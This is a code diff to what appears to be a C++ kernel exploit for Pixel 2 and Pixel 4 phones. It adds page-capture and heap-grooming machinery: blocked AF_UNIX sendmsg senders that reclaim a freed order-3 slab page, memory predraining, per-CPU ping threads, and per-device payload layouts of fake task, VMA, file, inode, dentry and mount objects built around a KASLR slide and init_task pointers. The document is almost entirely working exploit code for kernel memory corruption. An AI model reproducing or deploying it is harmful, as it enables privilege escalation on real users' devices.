@@ -28,6 +28,8 @@
 #include <dirent.h>
 #include <signal.h>
 #include <sys/resource.h>
+#include <sys/mman.h>
+#include <pthread.h>
 
 #include <algorithm>
 #include <array>
@@ -50,48 +52,55 @@ namespace {
                                                      : kernel::PIXEL4_ABI;
     }
 
-    /* Fake read-path objects live between the normal lock slot and fake_task,
-     * then every pair slot starts at 0x4000.  All offsets are user-buffer
-     * offsets; the kernel address of slot X is page_base - skb_data_delta + X. */
-    constexpr size_t kFakeVma1Off = 0x2300;
-    constexpr size_t kFakeVma2Off = 0x23c0;
-    constexpr size_t kFakeFile1Off = 0x2480;
-    constexpr size_t kFakeFile2Off = 0x2580;
-    constexpr size_t kFakeInode1Off = 0x2680;
-    constexpr size_t kFakeInode2Off = 0x2700;
-    constexpr size_t kFakeMountOff = 0x2800;
-    constexpr size_t kFakeDentry1Off = 0x2900;
-    constexpr size_t kFakeDentry2Off = 0x2a00;
-    constexpr size_t kFakeRootDentryOff = 0x2b00;
-    constexpr size_t kStaticNameOff = 0x2c00;
-    constexpr size_t kPairBaseOff = 0x4000;
-    constexpr size_t kPairStride = 0x100;
-    constexpr size_t kMaxPairs = 48;
-    /* 896-byte mm_struct slabs use SLUB cpu_partial=13 objects.  With only
-     * the original 6 spray slabs there were roughly 15 full->partial slab
-     * transitions, which can miss the per-CPU drain window when CPU4 already
-     * holds partial slabs.  Sixteen spray plus eight prepare slabs give
-     * ~26 transitions, enough to guarantee a drain that includes the target
-     * slab before the leak memfd is closed. */
+    /* Per-target payload layouts.  Pixel 4 still uses the SKB-fragment
+     * layout (offsets above its 0xe80 head delta).  Pixel 2 captures the
+     * payload in a single 4 KiB anonymous user page, so every fake object
+     * must live below offset 0x1000. */
+    struct PayloadLayout final {
+        size_t lock;
+        size_t w0;
+        size_t fake_task;
+        size_t fops;
+        size_t vma1;
+        size_t vma2;
+        size_t file1;
+        size_t file2;
+        size_t inode1;
+        size_t inode2;
+        size_t mount;
+        size_t dentry1;
+        size_t dentry2;
+        size_t root_dentry;
+        size_t static_name;
+        size_t pair_base;
+    };
+    constexpr PayloadLayout kPixel4Payload{
+            0x1350, 0x2220, 0x3200, 0x1000,
+            0x2300, 0x23c0, 0x2480, 0x2580, 0x2680, 0x2700,
+            0x2800, 0x2900, 0x2a00, 0x2b00, 0x2c00, 0x3c00};
+    constexpr PayloadLayout kPixel2Payload{
+            0x0010, 0x0050, 0x0110, 0x0990,
+            0x0a00, 0x0ab0, 0x0b60, 0x0ba0, 0x0be0, 0x0c30,
+            0x0c80, 0x0d70, 0x0de0, 0x0e50, 0x0ec0, 0x0010};
+    constexpr size_t kPixel2CtlBytes = 16385;
+    constexpr size_t kPixel2CtlCmsgLen = 16376;
+    static_assert(kPixel2Payload.static_name + 2 <= 0x1000,
+                  "pixel2 payload must fit in one 4 KiB page");
+    static_assert(kPixel4Payload.pair_base + 0x90 <= 0x8ec0,
+                  "pixel4 fake waiter payload must fit in one order-3 frag");
+    constexpr size_t kPixel2PredrainMaxBytes = 1792ULL << 20;
+    constexpr size_t kPixel2PredrainMinBytes = 128ULL << 20;
+    constexpr size_t kPixel2PredrainReserveBytes = 256ULL << 20;
+    constexpr size_t kPixel2KASLRPostBytes = 128ULL << 20;
+    constexpr size_t kPixel2PostCaptureBytes = 256ULL << 20;
+
+    /* Pixel 4 SKB-fragment reclaim constants. */
     constexpr size_t kSpraySlabs = 16;
-    /* Reclaim order-3 pages from the buddy allocator.  First exhaust the
-     * existing order-3+ free blocks *before* freeing the target slab, so the
-     * target page cannot merge with a free buddy and lands at the head of the
-     * order-3 list.  Then free the target and allocate a small post-free burst
-     * of identical payload SKBs to capture it deterministically. */
     constexpr size_t kReclaimPrefillMsgsTarget = 2048;
     constexpr size_t kReclaimMsgsTarget = 256;
     constexpr size_t kReclaimSocketPairs = 32;
-    /* A 0x8e80-byte unix stream message is split into exactly one skb with a
-     * 3712-byte kmalloc-4k linear head and a single order-3 frag
-     * (UNIX_SKB_FRAGS_SZ is 0x8000 here).  Keeping the message at this size
-     * avoids the second skb's order-2/order-1/order-0 fragments: when a freed
-     * target slab has coalesced to a higher buddy order, those lower-order
-     * allocations can split and steal the target order-3 page before the next
-     * order-3 payload send, leaving stale mm_struct contents in the page. */
-    static_assert(kPairBaseOff + (kMaxPairs - 1) * kPairStride + 0x90 <=
-                          PIXEL4_ABI.reclaim_message_bytes,
-                  "fake waiter payload must fit in one order-3 frag");
+    constexpr size_t kPairStride = 0x100;
+    constexpr size_t kMaxPairs = 1;
 
     constexpr uint64_t kMapMagic1 = 0x1111222233334444ULL;
     constexpr uint64_t kMapMagic2 = 0x5555666677778888ULL;
@@ -108,6 +117,8 @@ namespace {
         std::vector<pid_t> post_children;
         std::vector<int32_t> post_memfds;
         int32_t leak_memfd = -1;
+        pid_t leak_child_pid = -1;
+        int32_t leak_exit_fd = -1;
         int32_t reclaim_fd[2] = {-1, -1};
         std::vector<int32_t> pool_fds;
         std::vector<int32_t> reclaim_senders;
@@ -122,6 +133,8 @@ namespace {
         uintptr_t fake_vma = 0;
         uintptr_t pair_base = 0;
         int32_t next_pair = 0;
+        void *capture_map = nullptr;
+        size_t capture_map_len = 0;
         bool active = false;
     };
 
@@ -135,6 +148,192 @@ namespace {
 
     void install_exit_thread_handler();
     void terminate_extra_threads();
+    void stop_ping_hold_workers();
+
+    struct CtlPageSender final {
+        volatile uint32_t go = 0;
+        volatile uint32_t ready = 0;
+        volatile uint32_t entered = 0;
+        volatile uint32_t done = 0;
+        const unsigned char *buf = nullptr;
+        size_t len = 0;
+        int32_t send_fd = -1;
+        int32_t recv_fd = -1;
+        pthread_t thread{};
+        bool started = false;
+        long ret = 0;
+        int32_t err = 0;
+    };
+
+    constexpr size_t kCtlCaptureSenders = 32;
+    CtlPageSender g_ctl_senders[kCtlCaptureSenders];
+    size_t g_ctl_sender_count = 0;
+
+    void *ctl_page_sender_thread(void *arg) {
+        auto *s = static_cast<CtlPageSender *>(arg);
+        __atomic_store_n(&s->ready, 1, __ATOMIC_RELEASE);
+        while (__atomic_load_n(&s->go, __ATOMIC_ACQUIRE) == 0) {
+            support::futex_op(reinterpret_cast<uint32_t *>(
+                                      const_cast<uint32_t *>(&s->go)),
+                              FUTEX_WAIT, 0, nullptr, nullptr, 0);
+        }
+        __atomic_store_n(&s->entered, 1, __ATOMIC_RELEASE);
+        unsigned char byte = 0x5a;
+        struct iovec iov {};
+        iov.iov_base = &byte;
+        iov.iov_len = 1;
+        struct msghdr msg {};
+        msg.msg_iov = &iov;
+        msg.msg_iovlen = 1;
+        msg.msg_control = const_cast<unsigned char *>(s->buf);
+        msg.msg_controllen = s->len;
+        errno = 0;
+        const long ret = sendmsg(s->send_fd, &msg, 0);
+        const int32_t err = errno;
+        s->ret = ret;
+        s->err = err;
+        __atomic_store_n(&s->done, 1, __ATOMIC_RELEASE);
+        return nullptr;
+    }
+
+    /* Arm blocked AF_UNIX sendmsg threads whose 16385-byte control buffers
+     * will be allocated by sock_kmalloc(GFP_KERNEL) only after the target slab
+     * is released.  Each allocation consumes one order-3 page from the head of
+     * the Unmovable free list; several senders cover the target when it was
+     * freed to the tail behind a few existing blocks. */
+    bool arm_ctl_page_sender(const unsigned char *buf, size_t len) {
+        if (g_ctl_sender_count != 0) return false;
+        for (size_t idx = 0; idx < kCtlCaptureSenders; idx++) {
+            CtlPageSender &s = g_ctl_senders[idx];
+            int32_t sv[2] = {-1, -1};
+            if (socketpair(AF_UNIX, SOCK_STREAM, 0, sv) != 0) break;
+            const int32_t small_sndbuf = 8192;
+            (void) setsockopt(sv[0], SOL_SOCKET, SO_SNDBUF,
+                              &small_sndbuf, sizeof(small_sndbuf));
+            const int32_t fl = fcntl(sv[0], F_GETFL, 0);
+            if (fl >= 0) (void) fcntl(sv[0], F_SETFL, fl | O_NONBLOCK);
+            const unsigned char byte = 0x41;
+            for (int32_t i = 0; i < 65536; i++) {
+                const ssize_t n = send(sv[0], &byte, 1, 0);
+                if (n == 1) continue;
+                if (n < 0 && errno == EINTR) continue;
+                break;
+            }
+            if (fl >= 0) (void) fcntl(sv[0], F_SETFL, fl & ~O_NONBLOCK);
+            s.go = 0;
+            s.ready = 0;
+            s.entered = 0;
+            s.done = 0;
+            s.ret = 0;
+            s.err = 0;
+            s.buf = buf;
+            s.len = len;
+            s.send_fd = sv[0];
+            s.recv_fd = sv[1];
+            if (pthread_create(&s.thread, nullptr,
+                               ctl_page_sender_thread, &s) != 0) {
+                close(sv[0]);
+                close(sv[1]);
+                s.send_fd = -1;
+                s.recv_fd = -1;
+                break;
+            }
+            s.started = true;
+            g_ctl_sender_count++;
+            for (int32_t i = 0; i < 100000; i++) {
+                if (__atomic_load_n(&s.ready, __ATOMIC_ACQUIRE)) break;
+#if defined(__aarch64__)
+                __asm__ volatile("yield" ::: "memory");
+#endif
+            }
+        }
+        return g_ctl_sender_count > 0;
+    }
+
+    void stop_ctl_page_sender() {
+        for (size_t idx = 0; idx < kCtlCaptureSenders; idx++) {
+            CtlPageSender &s = g_ctl_senders[idx];
+            if (!s.started) {
+                if (s.send_fd >= 0) close(s.send_fd);
+                if (s.recv_fd >= 0) close(s.recv_fd);
+                s.send_fd = -1;
+                s.recv_fd = -1;
+                continue;
+            }
+            if (__atomic_load_n(&s.go, __ATOMIC_ACQUIRE) == 0) {
+                __atomic_store_n(&s.go, 1, __ATOMIC_RELEASE);
+                (void) support::futex_op(
+                        reinterpret_cast<uint32_t *>(
+                                const_cast<uint32_t *>(&s.go)),
+                        FUTEX_WAKE, 1, nullptr, nullptr, 0);
+            }
+            unsigned char drain[4096];
+            for (int32_t round = 0;
+                 round < 200 &&
+                 !__atomic_load_n(&s.done, __ATOMIC_ACQUIRE);
+                 round++) {
+                while (s.recv_fd >= 0 &&
+                       recv(s.recv_fd, drain, sizeof(drain),
+                            MSG_DONTWAIT) > 0) {
+                }
+                if (__atomic_load_n(&s.done, __ATOMIC_ACQUIRE)) break;
+                usleep(1000);
+            }
+            if (!__atomic_load_n(&s.done, __ATOMIC_ACQUIRE) &&
+                s.recv_fd >= 0) {
+                close(s.recv_fd);
+                s.recv_fd = -1;
+                for (int32_t round = 0;
+                     round < 100 &&
+                     !__atomic_load_n(&s.done, __ATOMIC_ACQUIRE);
+                     round++) {
+                    usleep(1000);
+                }
+            }
+            (void) pthread_join(s.thread, nullptr);
+            if (s.send_fd >= 0) close(s.send_fd);
+            if (s.recv_fd >= 0) close(s.recv_fd);
+            s.send_fd = -1;
+            s.recv_fd = -1;
+            s.buf = nullptr;
+            s.len = 0;
+            s.started = false;
+        }
+        g_ctl_sender_count = 0;
+    }
+
+    bool release_ctl_page_sender() {
+        if (g_ctl_sender_count == 0) return false;
+        bool any_blocked = false;
+        for (size_t idx = 0; idx < g_ctl_sender_count; idx++) {
+            CtlPageSender &s = g_ctl_senders[idx];
+            __atomic_store_n(&s.go, 1, __ATOMIC_RELEASE);
+            (void) support::futex_op(
+                    reinterpret_cast<uint32_t *>(
+                            const_cast<uint32_t *>(&s.go)),
+                    FUTEX_WAKE, 1, nullptr, nullptr, 0);
+            for (int32_t i = 0; i < 100000; i++) {
+                if (__atomic_load_n(&s.entered, __ATOMIC_ACQUIRE)) break;
+#if defined(__aarch64__)
+                __asm__ volatile("yield" ::: "memory");
+#endif
+            }
+            /* Let the sender enter ___sys_sendmsg and allocate its control
+             * buffer before waking the next one. */
+            for (int32_t i = 0; i < 20; i++) {
+                if (__atomic_load_n(&s.done, __ATOMIC_ACQUIRE)) break;
+                usleep(100);
+            }
+            if (__atomic_load_n(&s.done, __ATOMIC_ACQUIRE)) {
+                pr_warning("[select-spray] ctl sender %zu returned ret=%ld errno=%d\n",
+                           idx, s.ret, s.err);
+            } else {
+                any_blocked = true;
+            }
+        }
+        usleep(2000);
+        return any_blocked;
+    }
 
     struct PendingSelect final {
         uintptr_t target = 0;
@@ -215,6 +414,8 @@ namespace {
                  * different CPU, so the target slab is not discarded on the
                  * drained CPU and the order-3 reclaim misses it. */
                 terminate_extra_threads();
+                __atomic_store_n(&g_ks_for_child->child_ready, 1,
+                                 __ATOMIC_RELEASE);
             }
             if (g_leak_gate_read >= 0) {
                 char c = 0;
@@ -325,12 +526,31 @@ namespace {
     }
 
     void cleanup_heap_state(bool close_page) {
+        stop_ctl_page_sender();
+        stop_ping_hold_workers();
+        if (g_heap.capture_map) {
+            munmap(g_heap.capture_map, g_heap.capture_map_len);
+            g_heap.capture_map = nullptr;
+            g_heap.capture_map_len = 0;
+        }
+        if (g_heap.leak_exit_fd >= 0) {
+            const char c = 1;
+            (void) write(g_heap.leak_exit_fd, &c, 1);
+            close(g_heap.leak_exit_fd);
+            g_heap.leak_exit_fd = -1;
+        }
+        if (g_heap.leak_child_pid > 0) {
+            kill_and_reap(g_heap.leak_child_pid);
+            g_heap.leak_child_pid = -1;
+        }
         close_memfds(g_heap.prepare_memfds);
         close_memfds(g_heap.spray_memfds);
         close_memfds(g_heap.pre_memfds);
         close_memfds(g_heap.post_memfds);
         if (g_heap.leak_memfd >= 0) {
-            close(g_heap.leak_memfd);
+            errno = 0;
+            int cr = close(g_heap.leak_memfd);
+            pr_info("[select-spray] close leak_memfd ret=%d errno=%d\n", cr, errno);
             g_heap.leak_memfd = -1;
         }
         reap_children(g_heap.prepare_children);
@@ -445,33 +665,219 @@ namespace {
         return warm_group(3712, 400, 1);
     }
 
-    /* Exiting tasks leave their mm borrowed as the CPU's lazy active_mm when
-     * the next task is idle or a kernel thread.  Each such CPU holds an
-     * mm_count reference until it next switches to a user task, which can pin
-     * the leak child's mm_struct long after it was reaped.  Run a short user
-     * thread on every allowed CPU so any borrowed mm reference is released. */
-    void *cpu_ping_thread(void *arg) {
-        const int32_t cpu = static_cast<int32_t>(reinterpret_cast<intptr_t>(arg));
+    /* Pre-created user threads switch every allowed CPU out of any borrowed
+     * lazy active_mm while the target slab is pinned, dropping mm_count. */
+    constexpr size_t kPingHoldMax = CPU_SETSIZE;
+    struct PingHoldWorker final {
+        volatile uint32_t go = 0;
+        volatile uint32_t release = 0;
+        volatile uint32_t primed = 0;
+        volatile uint32_t ran = 0;
+        pthread_t thread{};
+        int32_t cpu = -1;
+        bool started = false;
+    };
+    PingHoldWorker *g_ping_hold = nullptr;
+    std::vector<PingHoldWorker *> g_ping_hold_groups;
+
+    void *ping_hold_thread(void *arg) {
+        auto *w = static_cast<PingHoldWorker *>(arg);
         cpu_set_t set;
         CPU_ZERO(&set);
-        CPU_SET(static_cast<size_t>(cpu), &set);
-        if (sched_setaffinity(0, sizeof(set), &set) != 0) return nullptr;
-        for (int32_t spin = 0; spin < 100000; spin++) {
-            if (sched_getcpu() == cpu) break;
+        CPU_SET(static_cast<size_t>(w->cpu), &set);
+        if (sched_setaffinity(0, sizeof(set), &set) != 0) {
+            pr_warning("[select-spray] ping hold affinity cpu=%d errno=%d\n",
+                       w->cpu, errno);
+        }
+        for (int32_t i = 0; i < 100000 && sched_getcpu() != w->cpu; i++) {
             sched_yield();
+        }
+        __atomic_store_n(&w->primed, 1, __ATOMIC_RELEASE);
+        while (__atomic_load_n(&w->go, __ATOMIC_ACQUIRE) == 0) {
+            (void) support::futex_op(const_cast<uint32_t *>(&w->go),
+                                     FUTEX_WAIT_PRIVATE, 0, nullptr, nullptr, 0);
+        }
+        __atomic_store_n(&w->ran, 1, __ATOMIC_RELEASE);
+        while (__atomic_load_n(&w->release, __ATOMIC_ACQUIRE) == 0) {
+            (void) support::futex_op(const_cast<uint32_t *>(&w->release),
+                                     FUTEX_WAIT_PRIVATE, 0, nullptr, nullptr, 0);
         }
         return nullptr;
     }
 
-    void release_lazy_active_mm_refs() {
-        const long ncpu = sysconf(_SC_NPROCESSORS_ONLN);
-        const long limit = std::min<long>(ncpu > 0 ? ncpu : 1, CPU_SETSIZE);
-        for (long cpu = 0; cpu < limit; cpu++) {
-            pthread_t tid;
-            void *arg = reinterpret_cast<void *>(static_cast<intptr_t>(cpu));
-            if (pthread_create(&tid, nullptr, cpu_ping_thread, arg) != 0) continue;
-            (void) pthread_join(tid, nullptr);
+    void start_ping_hold_workers() {
+        auto *group = new PingHoldWorker[kPingHoldMax];
+        g_ping_hold = group;
+        g_ping_hold_groups.push_back(group);
+        cpu_set_t allowed;
+        CPU_ZERO(&allowed);
+        if (sched_getaffinity(0, sizeof(allowed), &allowed) != 0) {
+            CPU_ZERO(&allowed);
+            const long n = sysconf(_SC_NPROCESSORS_ONLN);
+            for (long c = 0; c < n && c < CPU_SETSIZE; c++) {
+                CPU_SET(static_cast<size_t>(c), &allowed);
+            }
         }
+        for (size_t cpu = 0; cpu < kPingHoldMax; cpu++) {
+            if (!CPU_ISSET(cpu, &allowed)) continue;
+            PingHoldWorker &w = group[cpu];
+            w.cpu = static_cast<int32_t>(cpu);
+            if (pthread_create(&w.thread, nullptr, ping_hold_thread, &w) != 0) {
+                continue;
+            }
+            w.started = true;
+        }
+        for (size_t cpu = 0; cpu < kPingHoldMax; cpu++) {
+            PingHoldWorker &w = group[cpu];
+            if (!w.started) continue;
+            for (int32_t i = 0; i < 10000 &&
+                 __atomic_load_n(&w.primed, __ATOMIC_ACQUIRE) == 0; i++) {
+                sched_yield();
+                usleep(100);
+            }
+        }
+    }
+
+    void trigger_ping_hold_workers() {
+        if (!g_ping_hold) return;
+        for (size_t cpu = 0; cpu < kPingHoldMax; cpu++) {
+            PingHoldWorker &w = g_ping_hold[cpu];
+            if (!w.started) continue;
+            __atomic_store_n(&w.go, 1, __ATOMIC_RELEASE);
+            (void) support::futex_op(const_cast<uint32_t *>(&w.go),
+                                     FUTEX_WAKE_PRIVATE, 1, nullptr, nullptr, 0);
+        }
+        for (size_t cpu = 0; cpu < kPingHoldMax; cpu++) {
+            PingHoldWorker &w = g_ping_hold[cpu];
+            if (!w.started) continue;
+            for (int32_t i = 0; i < 10000 &&
+                 __atomic_load_n(&w.ran, __ATOMIC_ACQUIRE) == 0; i++) {
+                sched_yield();
+                usleep(100);
+            }
+        }
+    }
+
+    void stop_ping_hold_workers() {
+        if (!g_ping_hold) return;
+        for (size_t cpu = 0; cpu < kPingHoldMax; cpu++) {
+            PingHoldWorker &w = g_ping_hold[cpu];
+            if (!w.started) continue;
+            __atomic_store_n(&w.release, 1, __ATOMIC_RELEASE);
+            (void) support::futex_op(const_cast<uint32_t *>(&w.release),
+                                     FUTEX_WAKE_PRIVATE, 1, nullptr, nullptr, 0);
+        }
+        for (size_t cpu = 0; cpu < kPingHoldMax; cpu++) {
+            PingHoldWorker &w = g_ping_hold[cpu];
+            if (!w.started) continue;
+            (void) pthread_detach(w.thread);
+        }
+        g_ping_hold = nullptr;
+    }
+
+    /* Populate the Normal zone with freshly coalesced high-order blocks
+     * immediately before the burst so the target SLUB page is allocated from
+     * Normal, matching the GFP_KERNEL control-buffer allocation zone. */
+    bool seed_normal_high_order_pages() {
+        constexpr size_t kSeedBytes = 32ULL << 20;
+        void *p = mmap(nullptr, kSeedBytes, PROT_READ | PROT_WRITE,
+                       MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+        if (p == MAP_FAILED) {
+            pr_warning("[select-spray] seed mmap failed errno=%d\n", errno);
+            return false;
+        }
+        auto *bytes = static_cast<volatile unsigned char *>(p);
+        for (size_t off = 0; off < kSeedBytes; off += 4096) {
+            bytes[off] = 1;
+        }
+        (void) munmap(p, kSeedBytes);
+        return true;
+    }
+
+    /* Drain the Normal zone's MIGRATE_MOVABLE orders 0..2 with anonymous
+     * pages while the target slab is still pinned, so the next MOVABLE page
+     * fault after the target order-3 slab is freed splits that exact block. */
+    size_t read_memfree_bytes() {
+        std::FILE *f = std::fopen("/proc/meminfo", "r");
+        if (!f) return 0;
+        char line[128];
+        size_t bytes = 0;
+        while (std::fgets(line, sizeof(line), f)) {
+            unsigned long kb = 0;
+            if (std::sscanf(line, "MemFree: %lu kB", &kb) == 1) {
+                bytes = static_cast<size_t>(kb) * 1024ULL;
+                break;
+            }
+        }
+        std::fclose(f);
+        return bytes;
+    }
+
+    /* Drain order-0..2 Movable pages until MemFree is near the reserve (or
+     * the minimum drain is reached), while the target slab is still pinned.
+     * This makes the post-free fault loop fall through to the order-3 free
+     * lists even after a previous run has left most of memory free. */
+    void *predrain_movable_pages() {
+        void *p = mmap(nullptr, kPixel2PredrainMaxBytes, PROT_READ | PROT_WRITE,
+                       MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+        if (p == MAP_FAILED) {
+            pr_warning("[select-spray] predrain mmap failed errno=%d\n", errno);
+            return nullptr;
+        }
+        auto *b = static_cast<volatile unsigned char *>(p);
+        size_t allocated = 0;
+        for (size_t off = 0; off < kPixel2PredrainMaxBytes; off += 4096) {
+            b[off] = 1;
+            allocated += 4096;
+            if ((off & ((16ULL << 20) - 1)) == 0 &&
+                allocated >= kPixel2PredrainMinBytes) {
+                const size_t free_bytes = read_memfree_bytes();
+                if (free_bytes != 0 &&
+                    free_bytes <= kPixel2PredrainReserveBytes) {
+                    allocated = off + 4096;
+                    break;
+                }
+            }
+        }
+        pr_info("[select-spray] predrain allocated=%zuMB\n",
+                allocated >> 20);
+        return p;
+    }
+    bool prepare_capture_pages(size_t bytes) {
+        if (g_heap.capture_map) return g_heap.capture_map_len >= bytes;
+        void *p = mmap(nullptr, bytes,
+                       PROT_READ | PROT_WRITE,
+                       MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+        if (p == MAP_FAILED) {
+            pr_warning("[select-spray] capture mmap failed errno=%d\n", errno);
+            return false;
+        }
+        /* Pre-allocate the page-table pages for the whole capture range,
+         * then drop the data pages.  Faulting payload pages after the target
+         * slab is freed then allocates only Movable data pages and cannot
+         * lose the target to a page-table allocation. */
+        auto *base = static_cast<volatile unsigned char *>(p);
+        constexpr size_t kPmd = 2ULL << 20;
+        for (size_t off = 0; off < bytes; off += kPmd) {
+            base[off] = 1;
+        }
+        (void) madvise(p, bytes, MADV_DONTNEED);
+        g_heap.capture_map = p;
+        g_heap.capture_map_len = bytes;
+        return true;
+    }
+
+    bool capture_payload_in_user_pages(const unsigned char *payload, size_t bytes) {
+        constexpr size_t kPage = 4096;
+        if ((!g_heap.capture_map || g_heap.capture_map_len < bytes) &&
+            !prepare_capture_pages(bytes)) return false;
+        auto *base = static_cast<volatile unsigned char *>(g_heap.capture_map);
+        for (size_t off = 0; off < bytes; off += kPage) {
+            base[off] = payload[0];
+            memcpy(const_cast<unsigned char *>(base + off), payload, kPage);
+        }
+        __asm__ volatile("" ::: "memory");
+        return true;
     }
 
     void create_reclaim_pool() {
@@ -555,6 +961,10 @@ namespace {
         };
         mark(g_heap.reclaim_fd[0]);
         mark(g_heap.reclaim_fd[1]);
+        for (size_t i = 0; i < g_ctl_sender_count; i++) {
+            mark(g_ctl_senders[i].send_fd);
+            mark(g_ctl_senders[i].recv_fd);
+        }
         for (int32_t fd : g_heap.pool_fds) mark(fd);
         for (int32_t fd : g_heap.reclaim_senders) mark(fd);
         for (rlim_t fd = 0; fd < max_fd; fd++) {
@@ -582,37 +992,38 @@ namespace {
         put64(skb, w0_off + 0x48, 0);
     }
 
-    void fill_fake_task(unsigned char *skb,
+    void fill_fake_task(unsigned char *skb, size_t task_off,
                         const kernel::TargetAbiGeometry &abi) {
         const kernel::FakeTaskGeometry &ft = abi.fake_task;
-        put32(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.usage_off), 0x100);
-        put32(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.prio_off),
+        put32(skb, task_off + static_cast<size_t>(ft.usage_off), 0x100);
+        put32(skb, task_off + static_cast<size_t>(ft.prio_off),
               static_cast<uint32_t>(FAKE_TASK_PRIO));
-        put32(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.normal_prio_off),
+        put32(skb, task_off + static_cast<size_t>(ft.normal_prio_off),
               static_cast<uint32_t>(FAKE_TASK_PRIO));
-        put32(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.pi_lock_off), 0);
-        put64(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.pi_waiters_off), 0);
-        put64(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.pi_waiters_off) + 8, 0);
-        put64(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.task_group_off),
+        put32(skb, task_off + static_cast<size_t>(ft.pi_lock_off), 0);
+        put64(skb, task_off + static_cast<size_t>(ft.pi_waiters_off), 0);
+        put64(skb, task_off + static_cast<size_t>(ft.pi_waiters_off) + 8, 0);
+        put64(skb, task_off + static_cast<size_t>(ft.task_group_off),
               profile::slide_root_task_group());
         if (ft.pi_top_task_off != 0) {
-            put64(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.pi_top_task_off),
+            put64(skb, task_off + static_cast<size_t>(ft.pi_top_task_off),
                   profile::slide_init_task());
         }
-        put64(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.pi_blocked_on_off), 0);
+        put64(skb, task_off + static_cast<size_t>(ft.pi_blocked_on_off), 0);
     }
 
     void fill_fake_path(unsigned char *skb, uintptr_t payload_base,
+                        const PayloadLayout &pl,
                         uintptr_t fake_file, uintptr_t fake_inode,
                         size_t dentry_off, size_t file_off, size_t inode_off,
                         uint64_t magic_start, uintptr_t vm_next,
                         uint64_t mm_binfmt_off) {
-        const uintptr_t fake_mount = payload_base + kFakeMountOff;
+        const uintptr_t fake_mount = payload_base + pl.mount;
         const uintptr_t fake_vfsmount = fake_mount + 0x20;
-        const uintptr_t fake_root = payload_base + kFakeRootDentryOff;
+        const uintptr_t fake_root = payload_base + pl.root_dentry;
         const uintptr_t fake_dentry = payload_base + dentry_off;
         const uintptr_t fake_vma = payload_base + (magic_start == kMapMagic1
-                ? kFakeVma1Off : kFakeVma2Off);
+                ? pl.vma1 : pl.vma2);
 
         /* Fake VMA: vm_file + valid addresses only; the initial PI write's
          * parent-side relink clobbers vm_end with mm_addr, which is harmless. */
@@ -646,70 +1057,69 @@ namespace {
         put64(skb, dentry_off + 0x18, fake_root);
         put32(skb, dentry_off + 0x20, 0);
         put32(skb, dentry_off + 0x24, 1);
-        put64(skb, dentry_off + 0x28, payload_base + kStaticNameOff);
+        put64(skb, dentry_off + 0x28, payload_base + pl.static_name);
         put64(skb, dentry_off + 0x30, 0);
         put64(skb, dentry_off + 0x60, 0);
         put64(skb, dentry_off + 0x68, 0);
 
         /* Shared fake mount + root dentry. */
-        put64(skb, kFakeMountOff + 0x10, fake_mount);
-        put64(skb, kFakeMountOff + 0x18, 0);
-        put64(skb, kFakeMountOff + 0x20, fake_root);
-        put64(skb, kFakeMountOff + 0x28, 0);
-        put64(skb, kFakeMountOff + 0x30, 0);
-        put64(skb, kFakeMountOff + 0xe8, 0);
-        put64(skb, kFakeRootDentryOff + 0x10, 1);
-        put64(skb, kFakeRootDentryOff + 0x18, fake_root);
-        put64(skb, kFakeRootDentryOff + 0x60, 0);
-        skb[kStaticNameOff] = 'x';
-        skb[kStaticNameOff + 1] = 0;
+        put64(skb, pl.mount + 0x10, fake_mount);
+        put64(skb, pl.mount + 0x18, 0);
+        put64(skb, pl.mount + 0x20, fake_root);
+        put64(skb, pl.mount + 0x28, 0);
+        put64(skb, pl.mount + 0x30, 0);
+        put64(skb, pl.mount + 0xe8, 0);
+        put64(skb, pl.root_dentry + 0x10, 1);
+        put64(skb, pl.root_dentry + 0x18, fake_root);
+        put64(skb, pl.root_dentry + 0x60, 0);
+        skb[pl.static_name] = 'x';
+        skb[pl.static_name + 1] = 0;
     }
 
-    bool build_payload(unsigned char *skb, uintptr_t page_base,
+    bool build_payload(unsigned char *skb, uintptr_t payload_base,
                        const profile::SigreturnLayout &layout,
                        uintptr_t image_base, PageMode mode,
                        uintptr_t fixed_value, bool value_from_fops,
                        uintptr_t *value_out,
                        const kernel::TargetAbiGeometry &abi) {
-        const uintptr_t payload_base =
-                page_base - static_cast<uintptr_t>(abi.skb_data_delta);
+        const PayloadLayout &pl = abi.is_linux_4_4 ? kPixel2Payload : kPixel4Payload;
         memset(skb, 0, SKB_SEND_SIZE);
-        fill_fake_task(skb, abi);
+        fill_fake_task(skb, pl.fake_task, abi);
 
         if (mode == PageMode::Leak) {
             g_heap.payload_base = payload_base;
             for (size_t i = 0; i < kMaxPairs; i++) {
-                const size_t poff = kPairBaseOff + i * kPairStride;
+                const size_t poff = pl.pair_base + i * kPairStride;
                 fill_lock_waiter(skb, poff, poff + 0x40, payload_base);
             }
-            const uintptr_t vma1 = payload_base + kFakeVma1Off;
-            const uintptr_t vma2 = payload_base + kFakeVma2Off;
-            const uintptr_t file1 = payload_base + kFakeFile1Off;
-            const uintptr_t file2 = payload_base + kFakeFile2Off;
-            const uintptr_t inode1 = payload_base + kFakeInode1Off;
-            const uintptr_t inode2 = payload_base + kFakeInode2Off;
-            fill_fake_path(skb, payload_base, file1, inode1,
-                           kFakeDentry1Off, kFakeFile1Off, kFakeInode1Off,
+            const uintptr_t vma1 = payload_base + pl.vma1;
+            const uintptr_t vma2 = payload_base + pl.vma2;
+            const uintptr_t file1 = payload_base + pl.file1;
+            const uintptr_t file2 = payload_base + pl.file2;
+            const uintptr_t inode1 = payload_base + pl.inode1;
+            const uintptr_t inode2 = payload_base + pl.inode2;
+            fill_fake_path(skb, payload_base, pl, file1, inode1,
+                           pl.dentry1, pl.file1, pl.inode1,
                            kMapMagic1, vma2, abi.mm_binfmt_off);
-            fill_fake_path(skb, payload_base, file2, inode2,
-                           kFakeDentry2Off, kFakeFile2Off, kFakeInode2Off,
+            fill_fake_path(skb, payload_base, pl, file2, inode2,
+                           pl.dentry2, pl.file2, pl.inode2,
                            kMapMagic2, 0, abi.mm_binfmt_off);
             g_heap.fake_vma = vma1;
             g_heap.fake_inode = inode1;
